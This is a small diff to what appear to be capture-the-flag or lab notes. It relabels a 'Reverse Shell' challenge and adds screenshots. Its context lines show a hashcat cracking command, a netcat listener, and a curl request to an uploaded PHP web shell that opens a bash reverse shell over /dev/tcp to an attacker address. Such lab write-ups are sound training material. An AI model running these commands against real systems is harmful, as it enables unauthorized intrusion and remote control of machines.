@@ -180,7 +180,7 @@ hashcat -m 12100 -a 0 -w 3 -o pippincracked.txt hash.txt rockyoushort.txt
 
 ---
 
-## Challenge: Reverse Shell (Apache User Context)
+## Challenge: Reverse Shell
 ```bash
 # On Kali set up listener
 nc -lvnp 4444
@@ -189,4 +189,6 @@ nc -lvnp 4444
 curl "http://10.0.5.25/upload/dylwebshell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/10.0.17.29/4444+0>%261'"
 ```
 
----
+<img width="803" height="55" alt="image" src="https://github.com/user-attachments/assets/a5dc8e7e-f99b-4867-8aee-95fd7cca234d" />
+
+<img width="515" height="160" alt="image" src="https://github.com/user-attachments/assets/bed48f7b-c15c-4769-8a39-428a87db6221" />
